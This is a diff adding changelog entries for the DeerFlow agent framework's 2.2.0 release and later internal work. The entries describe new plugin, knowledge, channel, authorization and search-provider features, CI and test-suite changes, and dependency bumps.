+  image-precache settings, `tos_mount` and multi-gateway `ownership` — with a pointer to the
+  provider README; the EN and ZH deployment-guide provider comparison tables add the veFaaS row,
+  and the ZH configuration doc gains a veFaaS paragraph it lacked. Product and documentation links
+  in `.env.example`, both READMEs, the sandbox and configuration guides, the provider README and
+  the landing-page sandbox section append the `utm_campaign=deer_flow` parameter set.
+  ([#8719])
+
+- **tests:** Contributor test rules now match the module-suite hygiene policy: fold regression
+  cases into the owning module's existing suite instead of a one-fix test file, update or
+  delete superseded tests in the same change, and avoid `inspect.getsource` assertions —
+  stated in `AGENTS.md`, `backend/AGENTS.md`, `backend/tests/AGENTS.md` and a new "Test
+  footprint" block in the PR template. `CONTRIBUTING.md`, the backend `Makefile` and their
+  parallel-make test now describe the six duration-balanced shards CI runs, not four.
+  ([#8361])
+
+- **docs:** The root README is now an index: introduction, quick start and links to topic
+  guides under `docs/guide/`, which receive the reference text that had grown the README to
+  393 KB. Contributor test notes moved to `CONTRIBUTING.md`, unreferenced screenshots and
+  finished plan notes were removed, and `check_agent_guidance.py` now enforces size budgets
+  (16 KiB for the README, per-file and per-chain limits for `AGENTS.md` guides) so guidance
+  cannot regrow.
+  ([#8113])
+
+- **docs:** The tools and configuration guides and the tutorials now list the
+  tool names and `group` settings each example needs, so the documented
+  configurations actually expose the tools the walkthrough uses. The examples
+  are pinned by `backend/tests/test_tool_documentation.py`. ([#7922])
+
+- **docs:** Document the MiniMax API host choice by region in `.env.example`:
+  China uses `https://api.minimaxi.com` (the default) and International uses
+  `https://api.minimax.io`, configurable through `MINIMAX_API_HOST`. ([#7833])
+
+- **docs:** Replace the dead `pull/5224` links in the subagents reference (en
+  and zh) with the squash-merge commit permalink of the cited
+  tool-assembly-off-the-event-loop change; the PR and its issue counterpart
+  were deleted, so both URLs returned 404. ([#7849])
+
+### Internal
+
+- **ci:** A scheduled `actions/stale` workflow marks inactive issues and pull requests and closes
+  them after 90 days without activity, keeping the tracker from accumulating abandoned work. The
+  daily sweep labels issues and PRs quiet for 30 days `stale` and closes them after 60 more quiet
+  days, unstales on any activity, exempts `keep-open`, `P0` and `P1` — plus `reviewing` and drafts
+  for pull requests — and offers a dry-run dispatch; the job holds `actions: write` so a sweep that
+  hits its operation limit can replace its continuation cache and resume. The triage workflow
+  clears `stale` when a pull request receives new commits, tests pin the permissions and replay the
+  label-clearing script, and the policy is documented in `docs/guide/issue-pr-lifecycle.md`.
+  ([#8863])
+
+- **persistence:** Remove `ScheduledTaskRepository.delete`, which deleted a task after an owner
+  check only and had no production caller; the Gateway deletes through
+  `delete_with_queue_cancellation`, which refuses while an occurrence is launching or running and
+  cancels a queued one. The remaining delete is covered against real SQLite for the other-owner,
+  queued and launching cases. ([#8529])
+
+- **persistence:** Remove `ChannelConnectionRepository.close`, which disposed the process-global
+  persistence engine instead of anything the repository owned, so cleaning up one repository cut off
+  every store in the process. Nothing outside the tests called it; tests now close the engine
+  directly. ([#8515])
+
+- **deps:** Bump the transitive `opentelemetry-api` lock entry from 1.45.1 to 1.45.2
+  in `backend/uv.lock`.
+  ([#8473])
+
+- **deps:** Bump the transitive `wcmatch` lock entry from 10.1 to 11.2 in
+  `backend/uv.lock`.
+  ([#8464])
+
+- **deps:** Bump `next` from 16.4.1 to 16.4.5 in the frontend lockfile.
+  ([#8455])
+
+- **ci:** Backend and frontend CI jobs a pull request cannot affect are skipped. A shared `changes`
+  job runs `scripts/ci_changed_scopes.py` on the merge commit and gates the backend unit shards,
+  default-install collection and `lint-backend`, plus the frontend unit and lint jobs, on the diff
+  scope; pushes, `.github/` changes and undecodable diffs run every scope. A `frontend-scope-reads`
+  guard runs ungated on every PR, and superseded runs are cancelled.
+  ([#8435])
+
+- **tests:** Prune 76 redundant, dead and source-grep test suites from the backend and frontend suites
+  (79 files, about 9,000 lines).
+  ([#8433])
+
+- **ci:** Offline benchmark suites (`test_bench_*.py`) carry a `benchmark` marker and leave the core
+  backend shards for a path-triggered `backend-benchmark-tests.yml` workflow, so benchmark harness
+  scripts no longer inflate unrelated PRs. Run locally with `make test-benchmark`.
+  ([#8414])
+
+- **tests:** Remove three redundant backend suites (`test_image_result_idna_hosts.py`,
+  `test_safety_finish_reason_graph_integration.py`, `test_stream_get_action_rejected.py`) whose
+  coverage AST-mutation and bug-revert checks confirmed is duplicated in the remaining suites.
+  ([#8413])
+
+- **tests:** Eliminate about 140s of idle waits and SIGTERM grace timeouts across 7 slow
+  suites by shortening lease/poll fixtures to their behavioral minimums, caching dry-run
+  `make` probes, and observing artifact-transfer deadlines at transfer time.
+  ([#8374])
+
+- **tests:** Consolidate 57 fragmented single-fix test files into 8 module suites, remap the
+  shard-duration table and update the deermem-eviction benchmark README command, with no
+  change to the tested code.
+  ([#8372])
+
+- **tests:** Remove 32 superseded test suites shown redundant by statement/branch coverage,
+  mutmut hotspot mutation testing and 20 historical bug replays, and rewrite the
+  `inspect.getsource`-style assertions in 9 files as behavioral runtime assertions.
+  Hidden-answer and compaction-hash regressions fold into `test_channels.py` and
+  `test_compaction_event_identity.py`, and extension-contract default returns are asserted
+  directly.
+  ([#8362])
+
+- **ci:** The triage workflow gives `deploy/` changes the `area:ci` label. The
+  Helm chart tree had no `AREA_RULES` entry, so a chart-only PR reached merge
+  with no area label and was never routed to a reviewer who owns the chart;
+  the offline label-replay test now covers the chart paths so the gap cannot
+  reopen. ([#8285])
+
+- **ci:** The backend unit test workflow runs six shards instead of four, with the split
+  count taken from `strategy.job-total` so the matrix and `make test-shard` cannot drift
+  apart.
+  ([#8164])
+
+- **tests:** Boundary coverage for `deerflow.utils.bash_exit` and
+  `deerflow.utils.goal_objective`. New suites pin `bash_exit_status`'s exact `(status, marker)`
+  return for `Exit Code:` tails — embedded phrases, signed zero, negative and timeout codes,
+  trailing whitespace, and digit runs beyond CPython's `sys.get_int_max_str_digits()` cap, which
+  would raise on an `int()` regression — plus the goal-objective input boundaries. No production
+  changes.
+  ([#8048])
+
+- **ci:** PR triage labels every harness tree as `area:backend`. The rule enumerated the harness
+  subdirectories that map to the backend instead of the trees carrying a more specific label, so
+  thirteen of the twenty-eight directories under `deerflow/` — `community/`, `authz/`,
+  `scheduler/`, `storage/`, `tui/` and more — matched no area rule, and a PR touching only those
+  came out unlabelled. The harness now matches as a whole, excluding the six trees with dedicated
+  labels (agents, subagents, reflection, sandbox, skills, mcp).
+  ([#8029])
+
+- **deps:** Bump the transitive `oauthlib` lock entry from 4.0.0 to 4.0.1 in `backend/uv.lock`.
+  ([#8014])
+
+- **frontend:** Declare `engines` in `frontend/package.json`: `node >=22` and
+  `pnpm >=10.26.2`, matching the pinned `packageManager`, so package
+  managers can flag an unsupported Node or pnpm before it surfaces as a
+  confusing failure. ([#7952])
+
+- **tools:** Fold `get_available_tools`' config filtering into one
+  `_select_tool_configs` pass. The group, host-grant, conversation-reader,
+  knowledge and host-bash exclusions ran as sequential list rebuilds; they
+  are now per-entry predicates evaluated in a single pass with the
+  config-wide decisions (`knowledge_base.enabled`, host-bash allowance)
+  computed once up front, and the sync-invocable wrap moves into the final
+  dedup chain. No behavior change. ([#7950])
+
+- **deps:** Bump the transitive `pyasn1` lock entry from 0.6.4 to 0.6.5 in
+  `backend/uv.lock`. ([#7796])
+
+- **tests:** `tests/test_channel_credential_staging.py` passes on Windows. The
+  `_age` helper passed the POSIX-only `follow_symlinks=False` to `os.utime`,
+  which raises `NotImplementedError` there and killed 9 tests before they
+  exercised anything; the flag is now a keyword argument forwarded only by the
+  POSIX-only symlink case that needs it, so the symlink coverage on Linux and
+  macOS is unchanged. ([#7750])
+
+- **deps:** Bump `langgraph` from 1.2.9 to 1.2.14 in the backend lockfile, moving
+  `langgraph-sdk` from 0.4.4 to 0.4.10 with it. ([#7703])
+
+- **deps:** Bump the transitive `dnspython` lock entry from 2.8.0 to 2.9.0 in
+  `backend/uv.lock`. ([#7701])
+
+- **deps:** Bump `langgraph-api` from 0.10.0 to 0.15.0 in the backend
+  lockfile. ([#7700])
+
+- **deps:** Bump the transitive `multidict` lock entry from 6.7.1 to 6.9.1 in
+  `backend/uv.lock`. ([#7660])
+
+## [2.2.0] — 2026-10-29
+
+This section accumulates work toward the **2.2.0** milestone
+([2.2.0](https://github.com/bytedance/deer-flow/milestone/3)).
+This release closes that milestone with **1068 merged pull requests**.
+
+### Added
+
+- **plugins:** Add an administrator-only `GET /api/plugins/diagnostics`
+  endpoint returning a redacted snapshot of the Gateway process's retained
+  extension diagnostics. Each item carries a `source` restricted to dotted
+  identifiers of at most 256 characters (anything else comes back as
+  `[redacted]`), a `level` limited to `debug`/`info`/`warning`/`error`, and a
+  fixed category `summary` — extension loading, registration, router
+  mounting, or service start/stop — selected by message prefix, never the raw
+  exception text, which stays in the Gateway logs. Responses are sent with
+  `Cache-Control: private, no-store`. ([#7612])
+
+- **extensions:** Give the agent-teams example extension durable team public
+  state: three new model tools — `publish_team_state`, `read_team_state`, and
+  `update_team_state` — let members store objectives, plans, findings,
+  questions, and requirements that survive outside the shared message window.
+  Publishes are idempotent per member `request_id`, updates use
+  `expected_revision` optimistic concurrency so a stale writer receives the
+  current entry instead of overwriting, entries carry creator/editor and
+  source attribution, and state is bounded to 20 entries and 16,000 UTF-8
+  JSON bytes. Active state is injected into each member's shared context
+  ahead of recent messages, and the team browser page shows the state
+  snapshot with links back to source conversations. ([#7611])
+
+- **models:** Recognize `kimi-k3.1-pro` and `kimi-k3.1-pro-highspeed` under
+  the `moonshot-cn` managed preset with required thinking, preserved reasoning
+  history, vision support, and native `reasoning_effort` values
+  `low`/`high`/`max` (default `max`; unsupported values fall back to the
+  default). At the official `https://api.moonshot.cn/v1` endpoint,
+  `PatchedChatDeepSeek` now omits `thinking` and the fixed sampling keys
+  `temperature`, `top_p`, `n`, `presence_penalty`, and `frequency_penalty`
+  from the final request — including copies supplied through `extra_body`,
+  without mutating caller-owned mappings — so Moonshot applies its fixed
+  values. The endpoint check matches the effective request model including an
+  `extra_body.model` override; Kimi K2.5, unknown IDs, and other endpoints
+  are unchanged. ([#7566])
+
+- **jina:** Emit one bounded DEBUG completion summary per Jina crawl — a
+  `Jina crawl completed` line with an `outcome` (`success`, `error`, or
+  `cancelled`), a classified `reason` (`success`, `empty_response`,
+  `response_limit`, `invalid_configuration`, `nonretryable_http`,
+  `attempt_exhaustion`, `retry_after_unfit`, `budget_exhaustion`,
+  `request_failure`, or `cancellation`), HTTPX `post`/`stream` attempts
+  counted at call start, and monotonic `elapsed_seconds`/`backoff_seconds`
+  that measure actual waits, including a partially cancelled sleep. Enabled by
+  `log_level: debug` in root `config.yaml`; INFO emits nothing. Summaries
+  contain no URL, credentials, headers, bodies, or exception text, and a
+  failing logging handler is swallowed so diagnostics never mask a result or
+  cancellation; returns and error logs are unchanged. ([#6504])
+
+- **runtime:** Carry the web UI language (Settings > Appearance, `en-US` or
+  `zh-CN`) into runs as request-only `context.locale`: the Gateway validates it
+  against a finite allowlist and strips legacy `configurable` copies so it
+  never becomes a checkpoint default, `DynamicContextMiddleware` projects it
+  as a hidden `<response_language_preference>` human message that input
+  sanitization stops untrusted input from forging, and the lead agent writes
+  replies in it unless the user explicitly requests another language. Bundled
+  DeerMem stamps PII-redacted queued message copies with `deerflow_ui_locale`
+  and writes new facts and summary prose in the preferred language without
+  touching stored facts, JSON keys, or memory backend APIs. Runs without a
+  supported locale keep inferring language from the latest message. ([#7294])
+
+- **batch:** Add browser review of persisted subagent batch results: a new
+  owner-checked `GET .../subagent-batches/{batch_id}/items/{position}` route
+  serves `SubagentBatchService.read_browser_batch_item`, a fixed projection of
+  report, acceptance, timing, and evidence fields that never exposes prompts
+  or execution specs and works without a live batch worker or provider fetch.
+  Its evidence snapshot whitelists `knowledge_sources` v1 RAGFlow fields and
+  re-bounds legacy rows at read time (100 sources, 512-character names,
+  256-character IDs, 16,000-character text, up to 100 valid pages), counting
+  omissions instead of returning oversized data. The workspace batch panel
+  gains a per-item result dialog that renders the report with cited evidence
+  and refreshes after a retry or status change. ([#7006])
+
+- **knowledge:** Ship the optional `deerflow-extension-knowledge-platform`
+  example extension (phase 3 of the knowledge work): operator-configured
+  platform connections that reuse the knowledge-management
+  `ManagementProvider` factories, plus hierarchical logical spaces (up to 500
+  spaces, 200 members each, 1 MiB policy JSON) whose
+  `blocked`/`viewer`/`editor`/`manager` members inherit resources, operations,
+  tools, and processing defaults from ancestors and can only narrow them.
+  Routes under `/api/extensions/knowledge-platform` provide
+  administrator-only policy snapshots and atomic revision-checked policy
+  replacement (`409` on stale, written under `BEGIN IMMEDIATE`) plus
+  space-routed management operations that stack host plugin authorization for
+  both namespaces, an administrator floor, the space grant, and the existing
+  adapter and upstream grants. Space policy governs only these routes — it
+  does not reroute `knowledge_search` or grant chat retrieval — and SQLite
+  failures return a sanitized `503`. ([#7417])
+
+- **runtime:** Publish an authoritative `run.terminal` trace event for
+  completed runs: the owning worker's finalization confirms it as a run-scoped
+  singleton through the event store's atomic `put_if_absent`
+  (`confirm_terminal_event`) after the final commit ACK and Journal drain and
+  before evidence-receipt capture, carrying the final status (`success`,
+  `error`, `interrupted`, or `timeout`) plus `protocol_version: 1` metadata.
+  Confirmation requires `RunManager.terminal_event_status` — an attributable
+  final ACK owned by this worker — so a matching row read or rollback's
+  intermediate ACK grants no authority, and a conflict or unknown result fails
+  the seal without changing business status. Terminal acknowledgment also now
+  requires an explicitly successful durable `update_status` write, and the run
+  event stream contract documents the additive event. ([#7134])
+
+- **projects:** Add a `search_project_documents` shelf tool: document names
+  and summaries are matched first over the whole shelf, and only when that
+  yields too few hits does a content scan run under decoded-character budgets
+  (`projects.search_max_chars_per_document`, default 1,000,000 per document;
+  `projects.search_max_total_chars`, default 8,000,000 whole shelf; both read
+  per call, an invalid combination resetting them to the defaults). Content
+  hits carry original-text character offsets and neutralized excerpts that
+  feed `read_project_document(offset=...)`, and search never triggers
+  document conversion on the fly. The shelf is materialized in one snapshot
+  query shared by both tiers so a concurrent upload or trash cannot duplicate
+  or skip a match, and results report `stop_reason`, skipped counts, and
+  capped truncated/unscanned ID lists so partial coverage is never claimed as
+  complete. Config version bumps to 62. ([#7286])
+
+- **channels:** Add thread-scoped lifecycle helpers to the Feishu pending-card
+  registry — `discard_thread` retires every pending card registered for a
+  thread, `prune_expired` drops TTL-expired entries, and `get_pending_entry`
+  reads an entry without consuming it — and wire retirement into the
+  conversation lifecycle: `ChannelManager` looks up the old thread on `/new`
+  and calls the new `Channel.on_thread_replaced` hook, which Feishu implements
+  by discarding that thread's registry entries so stale card button clicks are
+  rejected instead of lingering. ([#7357])
+
+- **plugins:** Add the `deerflow-extension-report-sections` example extension:
+  a stateful `save_section` model tool stores a long report section by section
+  (outline at index 0, chapters at 1..N, 24,000-character cap per section) in
+  the plugin's own SQLite file scoped per user and thread, and a final
+  `section_index=999` call assembles every stored section into one markdown
+  document delivered as a tool artifact while only a short status line
+  re-enters the model context, keeping the full report out of the context
+  budget. Assembly drops a leading heading that restates the section title and
+  refuses assembled documents over the 60,000-byte cap, leaving the sections
+  stored. ([#7371])
+
+- **knowledge:** Add the optional `deerflow-extension-knowledge-management`
+  extension, which ingests documents into a WeKnora v0.8.3 base and reports
+  provider-owned processing snapshots without touching core retrieval.
+  Routes under `/api/extensions/knowledge-management` cover capabilities,
+  ingestion, status, reprocess, and cancel, each requiring a non-internal
+  administrator principal plus an operator grant in `config.yaml -> plugins:`
+  for the exact user, connection, base, and operation. Snapshots normalize
+  upstream state (unrecognized statuses stay `unknown`) without inventing
+  task IDs or per-stage success, writes are never retried automatically,
+  chunk overrides on parent-child bases fail with `422`, missing credentials
+  map to `503` via `ManagementCredentialUnavailable`, and logs keep only
+  exception types, HTTP status, and fixed categories. ([#7293])
+
+- **extensions:** Add `deerflow extensions list --json`, which serializes the
+  existing `list_configured()` inventory as a JSON array in configuration order
+  with only `name`, `package`, `entry_point`, `enabled`, and `required`; an
+  unconfigured package stays `"-"`, an empty inventory prints `[]`, and the
+  default table output is unchanged. The whole inventory is validated before any
+  stdout is written, so configuration errors still exit non-zero with diagnostics
+  on stderr and no partial output, and listing never resolves entry points or
+  exposes private plugin config or source metadata. ([#7351])
+
+- **workflows:** Add Phase 4 multi-Gateway coordination to the workflows
+  extension: a shared PostgreSQL `storage_url` opts out of the SQLite
+  single-owner lock, so a workflow started on one Gateway can be inspected,
+  approved, resumed, or canceled on another, and recovery after lease expiry
+  stays session-authorized rather than unattended — the recovering user
+  supplies a fresh capability. The host adds the `extension_execution_leases`
+  table (migration `0048_extension_execution_leases.py`); the public API adds
+  `ExecutionFence`, and `AgentRuns.start`/`cancel` check user, holder, epoch,
+  and expiry under a row lock inside the admission or cancellation
+  transaction, failing closed without run heartbeats or a cross-process
+  stream bridge. SQLite mode keeps the Phase 3 single-owner contract. ([#7138])
+
+- **agents:** Add the read-only `inspect_run_status` builtin tool, which returns
+  a content-free JSON snapshot of the current run — token usage totals, message
+  and tool-call counts, pending/in-progress todo counts, whether a compaction
+  summary exists, and context fill (`used_input_tokens`, `limit_tokens`,
+  `fraction`) computed from the last model-reported input against the effective
+  model's configured `context_window`. Counts are scoped to the current run when
+  pre-run message IDs are recorded under
+  `CURRENT_RUN_PRE_EXISTING_MESSAGE_IDS_KEY` and labeled `visible_state`
+  otherwise (if compaction removed every pre-run ID the uncertain label is kept
+  rather than claiming run scope); when a `task`/`batch_task` dispatch message
+  has folded a finished subagent's usage into its own, its input count is
+  excluded from the fill estimate. The tool never returns conversation or todo
+  text. ([#7297])
+
+- **community:** Migrate the You.com `web_search` tool to a coroutine over
+  `httpx.AsyncClient`; the sync `httpx.Client` version ran on the default
+  executor under `ainvoke`, holding a pool thread for the whole network
+  round-trip so parallel provider queries queued behind each other. The API
+  key and configured `max_results` are now resolved in a single
+  `_resolve_tool_settings` read through `asyncio.to_thread`, and the
+  `User-Agent`'s cold package-metadata read runs off-loop only on its first
+  call, later calls hitting the in-memory cache.
+  `backend/tests/blocking_io/test_youcom_search_async.py` pins the
+  loop-thread request, the off-loop config lookup, and the client factory
+  used — coverage a thread assertion alone would miss. ([#7186])
+
+- **tools:** Let the Exa `web_search` and `web_fetch` tools target an
+  Exa-compatible provider through a per-tool `base_url` config entry (highest
+  precedence) or the `EXA_BASE_URL` environment variable, falling back to the
+  SDK default `https://api.exa.ai` when neither is set. Overrides must be
+  absolute `http://`/`https://` URLs with a host and valid port and no query
+  string or fragment; whitespace and trailing slashes are trimmed, and an
+  invalid value raises a configuration error that does not echo the configured
+  value and never falls back to another host. Because a custom backend fetches
+  pages in its own network, `web_fetch` screens a configured base URL through
+  `validate_delegated_backend_url` and refuses one that resolves to a loopback,
+  private, or unverifiable address unless the tool entry sets
+  `network_isolation_confirmed: true`. The API key is sent to the configured
+  host in the `x-api-key` header. ([#7306])
+
+- **community:** Add `deerflow.community.jsonify.tools:dataset_rows_tool`, a
+  read-only tool that returns rows from maintained Jsonify datasets so the
+  agent reads a current table instead of scraping. The operator maps dataset
+  names to serve URLs in the tool entry (`datasets`, `max_rows`); the model
+  selects by name and never sees the URL — the credential must be https
+  without userinfo, pass `validate_public_http_url` before any request, and
+  is redacted from error text, while transport failures report only the
+  exception type. Paging follows `has_more`/`next_offset` with the dataset
+  version pinned after the first page, stops on an empty page or a cursor
+  that does not advance, clamps rows to `max_rows` with a `truncated` flag,
+  and strips the `_parent_row_id`/`_source_key` system columns. ([#7253])
+
+- **models:** Add scoped model controls to Web chats: a read-only
+  `POST /api/models/resolve` endpoint matches the caller's direct input
+  against English and Chinese selection phrases and returns a decision
+  scoped to `task`, `turn`, or `conversation`, authorizing the resolved
+  choice with `model:use` so a recognized but denied name becomes
+  `unavailable` instead of degrading into task text. Models gain up to 16
+  `aliases`; chat pages resolve ambiguous results through a human-input
+  prompt and keep conversation choices per-thread. Explicit selections
+  travel only through the run-only context keys `model_selection_requested`
+  and `subagent_model_name`, skip the graceful default-substitution
+  fallback at assembly, and `task_tool` accepts a per-child `model_name`
+  re-authorized at dispatch. ([#7249])
+
+- **community:** Migrate the GroundRoute `web_search` and `web_fetch` tools
+  to coroutines over `httpx.AsyncClient`; both previously used a sync
+  `httpx.Client`, so a tool invoked through `ainvoke` held a
+  default-executor thread for the whole network round-trip and parallel
+  provider queries queued behind each other. Each call resolves its API key
+  and configured `max_results` in one `_resolve_tool_settings` read (also
+  serving `web_fetch`, replacing the removed `_get_api_key` wrapper) and
+  runs it through `asyncio.to_thread` to keep the config file off the event
+  loop. `backend/tests/blocking_io/test_groundroute_search_async.py` pins
+  the loop-thread request, the off-loop lookup, and the client factory
+  used. ([#7183])
+
+- **deploy:** Let production Docker commands select a root dotenv file with
+  `DEER_FLOW_COMPOSE_ENV_FILE`, as in `DEER_FLOW_COMPOSE_ENV_FILE=... make
+  up`. The launcher resolves one path, relative selectors from the checkout
+  root, and feeds the same file to Compose `--env-file` interpolation, the
+  Gateway and provisioner `env_file` entries in `docker/docker-compose.yaml`
+  (now `${DEER_FLOW_COMPOSE_ENV_FILE:-../.env}`), the secret-resolution
+  probe, and `UV_EXTRAS` build-extra discovery, never sourcing it as shell
+  code. A missing, directory, or unreadable explicit selector fails before
+  Docker is invoked, while `make down` still stops the stack after the file
+  is removed; unset or empty selectors keep the optional repo-root `.env`
+  default. ([#6522])
+
+- **mcp:** Cache fully wrapped tools per unchanged server, selectively
+  rediscovering only missing or changed configurations after binding
+  reconciliation. Preserve successful zero-tool results separately from failures
+  and retain generation, shared-reset and stdio-owner fencing. ([#6795])
+
+- **channels:** IM bot credentials entered in the web UI now live in the shared
+  `channel_runtime_configs` table (migration `0044_channel_runtime_configs`)
+  instead of each host's plaintext `channels/runtime-config.json`. Each
+  provider's config is encrypted with `DEER_FLOW_CREDENTIALS_KEY`, a disconnect
+  is a plaintext tombstone that still overrides `config.yaml`, and every save
+  bumps a per-provider `version`. Every Gateway instance re-reads the table on
+  each request (the router no longer caches the merged config on `app.state`),
+  and under `channels.leader_lease` the holder compares the versions on every
+  renewal tick, so credentials saved or a disconnect made on any instance reach
+  the platform connection within one renewal interval instead of on the
+  holder's next restart; an instance taking a lease over reads a disconnect
+  instead of reviving cached credentials. The first start imports an existing
+  `runtime-config.json` (providers already in the table keep their row) and
+  deletes the plaintext file, so a downgrade must re-enter UI-configured bots.
+  Without a usable key, saving credentials answers `503` instead of storing
+  plaintext, and rows the key cannot decrypt read as not configured.
+  `database.backend: memory` keeps the JSON file. ([#6988])
+
+- **channels:** Option-based clarifications on the Feishu channel render as an
+  interactive button card instead of plain text: each option becomes a button
+  (up to 4 — beyond that the plain-text path reads better), a click resolves
+  the clarification exactly like typing the choice, and the card updates in
+  place to show the decision. The channel manager attaches the clarification
+  middleware's structured `human_input` payload to the outbound metadata so
+  channels can render richer affordances without a Gateway protocol change;
+  clicks arrive over the existing WebSocket long connection, and the callback
+  injects a hidden inbound carrying `human_input_response` so the run resumes
+  on the originating thread with Web-card parity, hidden from transcripts.
+  Clicks bind an unguessable middleware-issued request id, the originator's
+  `open_id` and one-time consumption — an identity mismatch keeps the entry
+  for the real originator, replays and stale cards are toast-only, and the
+  process-local registry fails closed under multi-worker deployments
+  (documented limitation). Gated by
+  `channels.feishu.card_interaction_enabled` (default off), because the Feishu
+  app needs a one-time `card.action.trigger` subscription under the callback
+  configuration tab and a newly published app version. ([#6670])
+
+- **tools:** Deferred tool discovery gains a `keywords:` query mode for
+  case-insensitive literal substring matching across tool names and
+  descriptions in any term order, so `keywords: notebook jupyter` now finds
+  `jupyter_notebook` where the regex path treated the whole query as a
+  pattern and missed it. Results rank by distinct term coverage, then name
+  hits, with stable catalog ties and a five-tool cap; at most 256 characters
+  after the prefix and 16 unique whitespace-separated terms are processed,
+  and punctuation stays literal. Bare regex queries, `+required`, exact
+  uncapped `select:` and schema promotion are unchanged. ([#6659])
+
+- **authz:** Settings gains an admin-only Users page, and disabled accounts
+  now say so on every session surface. The new `core/auth/admin-users.ts`
+  client calls `GET`/`PATCH /api/v1/admin/users` (PATCH sends only
+  `{disabled}`, the userId URI-encoded); `UserSettingsPage` lists email,
+  read-only role and disabled state per row with a suspend/restore toggle and
+  renders the Gateway's last-active-admin 409 detail verbatim; the nav entry
+  is hidden for non-admins and the `?settings=users` deep link validates
+  against an exhaustive section map. A 401 `account_disabled` body maps to a
+  dedicated auth result on the SSR, shared-fetcher and
+  `AuthProvider.refreshUser` paths, redirecting to a login page that states
+  the reason, while every other 401 keeps the existing `?next=` round-trip;
+  no `next` is preserved for disabled accounts, and `userSchema` is untouched
+  so rows from backends without the field render as active. ([#6641])
+
+- **skills:** A custom skill with malformed YAML no longer silently vanishes
+  from the skill list. Administrators see a "Could not load" section in
+  Capability Center → Skills for their own malformed custom skills, with the
+  package-relative file, the actual line/column when available, and a
+  targeted colon-quoting hint; diagnostics come from a separate
+  `GET /api/skills/diagnostics/custom` response with stable codes and never
+  become loadable skills, catalog entries or slash-picker entries — parsing
+  stays strict. Ownership checks resolve package and file paths before
+  reporting; other users', legacy/global, public, integration and externally
+  linked packages are excluded, and responses contain no host paths, source
+  excerpts or raw exceptions. "Reload skills" calls the existing admin reload
+  endpoint before refetching both lists, preserving local/peer cache
+  invalidation for subsequent runs; active runs keep their snapshots and
+  failed reloads keep the warning visible. ([#6623])
+
+- **projects:** Project shelf documents can carry an opt-in LLM summary that
+  gives the agent's retrieval decision more than the file name. Everything is
+  off until `projects.summaries_enabled` is set (new restart-required
+  `projects:` keys: `summary_max_bytes` (256), `summary_model_name`,
+  `summary_concurrency` (2), `summary_queue_size` (32),
+  `summary_timeout_seconds` (60); `config_version` 57 → 58). When enabled,
+  uploading or promoting a document enqueues a best-effort background job
+  that reads a bounded text window through `read_text_serving_path`, calls
+  the configured model once, and stores the sanitized output (strip leading
+  `<think>` reasoning, unwrap, single line, byte cap) on the row. Summaries
+  surface as a ` — <summary>` suffix on the injected `<documents>` index
+  line, a `summary` field in `list_project_documents` JSON, and in
+  `GET /api/projects/{id}/documents`; every failure mode leaves `summary`
+  NULL, which renders exactly as before, and a landing summary never
+  reorders the shelf. A bounded worker pool with a bounded queue bounds
+  in-flight provider work, and migration `0037_project_document_summaries`
+  adds the nullable column with no backfill. Summary text is LLM-processed
+  untrusted document content: it rides the same user-role transient channel
+  as document names and is tag-neutralized at both model-visible exits.
+  ([#6581])
+
+- **authz:** Operators can suspend an account and every authentication
+  surface rejects it while the row — credentials, role, OAuth linkage — is
+  retained, so re-enabling restores exactly what was suspended. A
+  `users.disabled` column (NOT NULL, server default `0`, migration
+  `0036_user_disabled`) is enforced at all four surfaces: password login
+  refuses before any credential comparison, JWT session resolution returns
+  `401 ACCOUNT_DISABLED` (new error code) so existing sessions die at the
+  next request, PAT resolution returns the generic 401 so the verdict
+  cannot serve as an oracle, and OAuth provisioning returns 403 with a
+  contact-admin message while keeping the IdP link.
+  `SQLiteUserRepository.set_disabled` is a field-scoped serialized write
+  with a last-active-admin guard — disabled admins cannot authenticate, so
+  they could not restore management access, and re-enabling is always
+  allowed — and the credential writer never writes `disabled`, so a stale
+  password-change snapshot cannot re-enable a suspended account.
+  `PATCH /api/v1/admin/users/{id}` is now a partial account update
+  (`system_role` and/or `disabled`): each present field routes to its
+  field-scoped writer, empty bodies return 422, and a new
+  last-active-admin 409 joins the unchanged 404/409 mappings. ([#6566])
+
+- **channels:** IM conversations can pick their model with
+  `/model <name>`, validated against the caller-visible `GET /api/models`
+  list (list membership doubles as the authorization check for user-owned
+  connections). The pin is written to thread metadata
+  (`channel_model_name`), survives a Gateway restart, and applies from the
+  next message in place — unlike `/agent use`, which must start a new
+  conversation because a thread's checkpoint lineage belongs to its
+  original agent. The pin wins after the Gateway config merge: because
+  `merge_run_context_overrides` copies the run context with `setdefault`,
+  a pin carried only there would silently lose to a session-configured
+  model, so `_apply_explicit_model_choice` normalizes all three carriers,
+  and like any explicitly requested model the pin also takes precedence
+  over a Custom Agent's configured model. `/model` with no arguments
+  reports the effective model and its source through one resolver
+  mirroring the run merge order (session layers default → channel → user,
+  the `context` carrier winning over `configurable`, both session-config
+  carriers scanned), `/model default` clears the pin, `/models` names it
+  in a footer, Telegram registers the handler, and `"model"` joins the
+  slash-skill reserved-name contract (backend `slash.py`,
+  `contracts/slash_skill_contract.json`, frontend `slash.ts`). Pin lookups
+  degrade instead of failing messages: a failed status lookup reports
+  `Current model: unknown`, and a transient pin-preload failure on a
+  reused thread no longer turns an ordinary chat into the generic
+  "An internal error occurred" reply. ([#6534])
+
+- **mcp:** `list_background_tasks` accepts an optional task `status`, so
+  agents can find failed tasks or tasks awaiting input instead of
+  filtering a truncated list of recent or active tasks only. The filter is
+  applied in SQL before the 20 most recent matches are returned, combines
+  with `active_only`, and omitting it preserves the existing behavior
+  including runtime user/thread/incarnation isolation. The Gateway list
+  endpoint also accepts validated `status` and `active_only` query
+  parameters, applied before its existing limit (default 50, range 1–100);
+  unknown statuses return 422. ([#6527])
+
+- **community:** Add You.com as an opt-in `web_search` provider
+  (`deerflow.community.youcom`). With no API key it calls the free keyless
+  endpoint `https://api.you.com/v1/agents/search`; setting `YDC_API_KEY` (or
+  the tool's `api_key` config) switches to the full Search API at
+  `https://api.you.com/v1/search` with an `X-API-Key` header — endpoint and
+  headers are always selected together, because the keyless endpoint rejects
+  an auth header and a stale key must never reach it. Both endpoints return
+  the same body, so one normalizer covers both: `web_search` returns
+  `{title, url, snippet}` results where `snippet` joins You.com's per-page
+  `snippets` array (falling back to `description` for news hits), and the
+  merged list is web-first and trimmed back to `count` because You.com
+  applies `count` per section. The provider joins the `make setup` search
+  picker as a no-key-required option and `make doctor`'s free providers, and
+  its requests carry a DeerFlow-identifying `User-Agent`. No new dependency;
+  no default changes for existing users. ([#6515])
+
